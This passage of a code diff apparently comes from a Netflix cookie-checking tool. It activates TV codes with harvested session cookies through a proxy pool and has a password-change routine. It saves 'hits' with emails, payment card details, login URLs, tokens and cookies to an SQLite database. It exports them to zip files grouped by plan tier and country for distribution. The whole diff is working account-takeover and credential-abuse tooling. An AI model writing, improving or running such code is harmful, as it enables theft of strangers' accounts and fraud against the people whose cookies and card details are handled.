+                                r'name="csrf"\s+value="([^"]+)"'):
                         m = re.search(pat, r.text, re.IGNORECASE)
                         if m:
                             csrf = m.group(1)
@@ -1094,17 +1151,17 @@ def tv_activate(cookies_list, code, proxy_pool=None, stop_flag=None, progress_cb
             for url, payload, mode in attempts:
                 try:
                     if mode == "json":
-                        r = s.post(url, json=payload, headers=common_headers, timeout=15, verify=False)
+                        r = s.post(url, json=payload, headers=common_headers,
+                                   timeout=15, verify=False)
                     else:
-                        r = s.post(url, data=payload, headers=common_headers, timeout=15, verify=False)
+                        r = s.post(url, data=payload, headers=common_headers,
+                                   timeout=15, verify=False)
                     txt = r.text.lower()
 
-                    if any(p in txt for p in (
-                        '"success":true', '"isactivated":true',
-                        '"activated":true', 'successfully activated',
-                        'tv code has been', 'code has been activated',
-                        'you can now stream',
-                    )):
+                    if any(p in txt for p in ('"success":true', '"isactivated":true',
+                                              '"activated":true', 'successfully activated',
+                                              'tv code has been', 'code has been activated',
+                                              'you can now stream')):
                         if 'invalid' not in txt and 'expired' not in txt and '"error"' not in txt[:300]:
                             return True, f"TV Code {code} activated with {email}!", email
 
@@ -1112,7 +1169,8 @@ def tv_activate(cookies_list, code, proxy_pool=None, stop_flag=None, progress_cb
                         last_error = "Invalid or expired TV code"
                         break
 
-                    if any(k in txt for k in ('sign in', 'login required', 'unauthorized', 'must be logged in')):
+                    if any(k in txt for k in ('sign in', 'login required', 'unauthorized',
+                                              'must be logged in')):
                         last_error = "Cookie lacks TV activation permission"
                         cookie_blocked = True
                         break
@@ -1161,14 +1219,50 @@ def change_password(netflix_id, old_pw, new_pw, proxy=None):
 
 
 # ===== DB =====
+_HITS_SCHEMA = [
+    ("email", "TEXT PRIMARY KEY"),
+    ("status", "TEXT"),
+    ("tier", "TEXT"),
+    ("country", "TEXT"),
+    ("country_name", "TEXT"),
+    ("plan", "TEXT"),
+    ("price", "TEXT"),
+    ("next_billing", "TEXT"),
+    ("card_display", "TEXT"),
+    ("profiles", "INTEGER"),
+    ("profile_names", "TEXT"),
+    ("profile_name", "TEXT"),
+    ("member_since", "TEXT"),
+    ("video_quality", "TEXT"),
+    ("screens", "TEXT"),
+    ("member_status", "TEXT"),
+    ("login_url", "TEXT"),
+    ("nftoken", "TEXT"),
+    ("cookie", "TEXT"),
+    ("extra_members", "INTEGER"),
+    ("verified", "TEXT"),
+    ("timestamp", "TEXT"),
+]
+
+_HITS_COLS = [name for name, _ in _HITS_SCHEMA]
+
+
 def init_db(db_path="netflix_hits.db"):
     conn = sqlite3.connect(db_path)
-    c = conn.cursor()
-    c.execute('''CREATE TABLE IF NOT EXISTS hits
-                 (email TEXT PRIMARY KEY, tier TEXT, country TEXT, plan TEXT,
-                  price TEXT, login_url TEXT, cookie TEXT, timestamp TEXT)''')
-    conn.commit()
-    conn.close()
+    try:
+        cols = ", ".join(f"{n} {t}" for n, t in _HITS_SCHEMA)
+        conn.execute(f"CREATE TABLE IF NOT EXISTS hits ({cols})")
+        # migrate older schemas
+        existing = {r[1] for r in conn.execute("PRAGMA table_info(hits)")}
+        for name, typ in _HITS_SCHEMA:
+            if name not in existing:
+                try:
+                    conn.execute(f"ALTER TABLE hits ADD COLUMN {name} {typ.split('PRIMARY KEY')[0].strip()}")
+                except Exception:
+                    pass
+        conn.commit()
+    finally:
+        conn.close()
 
 
 def save_hit_db(r: CheckResult, db_path="netflix_hits.db"):
@@ -1176,50 +1270,49 @@ def save_hit_db(r: CheckResult, db_path="netflix_hits.db"):
         return
     try:
         conn = sqlite3.connect(db_path)
-        c = conn.cursor()
-        c.execute('''INSERT OR REPLACE INTO hits VALUES (?,?,?,?,?,?,?,?)''',
-                  (r.email, r.tier, r.country_code, r.plan, r.price, r.login_url,
-                   r.cookie, datetime.now().strftime("%Y-%m-%d %H:%M:%S")))
+        placeholders = ",".join("?" * len(_HITS_COLS))
+        conn.execute(
+            f"INSERT OR REPLACE INTO hits ({','.join(_HITS_COLS)}) VALUES ({placeholders})",
+            (
+                r.email, r.status, r.tier, r.country_code, r.country_name, r.plan,
+                r.price, r.next_billing, r.card_display, r.profiles, r.profile_names,
+                getattr(r, "profile_name", "N/A"), r.member_since, r.video_quality,
+                r.screens, r.member_status, r.login_url, r.nftoken, r.cookie,
+                r.extra_members, getattr(r, "verified", "false"),
+                datetime.now().strftime("%Y-%m-%d %H:%M:%S"),
+            ),
+        )
         conn.commit()
         conn.close()
     except Exception:
         pass
 
 
-# ===== Export (matches screenshot structure) =====
+# ===== Export =====
 def build_hits_zip(hits) -> io.BytesIO:
     zb = io.BytesIO()
     struct = defaultdict(lambda: defaultdict(list))
     for r in hits:
-        tier = (r.tier or "OTHER").upper()
-        cc = (r.country_code or "XX").upper()
-        struct[tier][cc].append(r)
-
+        struct[r.tier or "OTHER"][(r.country_code or "XX").upper()].append(r)
     with zipfile.ZipFile(zb, 'w', zipfile.ZIP_DEFLATED) as z:
-        for tier, countries in sorted(struct.items()):
-            for cc, group in sorted(countries.items()):
-                blocks = []
-                for r in group:
-                    netscape = format_netscape_cookie(r.cookie)
-                    extra_bool = "true" if r.extra_members else "false"
-                    login_or_tok = r.nftoken if r.nftoken and r.nftoken != "N/A" else r.login_url
-                    block = (
-                        f"Email: {r.email}\n"
-                        f"Plan: {r.plan}\n"
-                        f"Status: {r.status}\n"
-                        f"Cookie: {r.cookie}\n"
-                        f"- Email: {r.email}\n"
-                        f"- Verified: {getattr(r, 'verified', 'false')}\n"
-                        f"- Profile: {getattr(r, 'profile_name', r.profile_names)}\n"
-                        f"- Plan: {r.plan}\n"
-                        f"- Next billing: {r.next_billing}\n"
-                        f"- Extra members: {extra_bool}\n"
-                        f"- Country: {r.country_code}\n"
-                        f"- Payments: {r.card_display}\n"
-                        f"- Cookies: {login_or_tok}\n\n"
-                        f"{netscape}\n"
-                    )
-                    blocks.append(block)
-                z.writestr(f"{tier}/{cc}.txt", "\n\n".join(blocks).encode('utf-8', 'replace'))
+        for tier, countries in struct.items():
+            for cc, group in countries.items():
+                txt = "\n\n".join(
+                    f"Email: {r.email}\n"
+                    f"Plan: {r.plan}\n"
+                    f"Status: {r.status}\n"
+                    f"Country: {r.country_code} - {r.country_name}\n"
+                    f"Price: {r.price}\n"
+                    f"Next billing: {r.next_billing}\n"
+                    f"Quality: {r.video_quality}\n"
+                    f"Screens: {r.screens}\n"
+                    f"Profiles: {r.profiles} ({r.profile_names})\n"
+                    f"Member since: {r.member_since}\n"
+                    f"Verified: {getattr(r, 'verified', 'false')}\n"
+                    f"Cookie: {r.cookie}\n"
+                    f"Login: {r.login_url}"
+                    for r in group
+                )
+                z.writestr(f"{tier}/{cc}.txt", txt.encode('utf-8', 'replace'))
     zb.seek(0)
     return zb
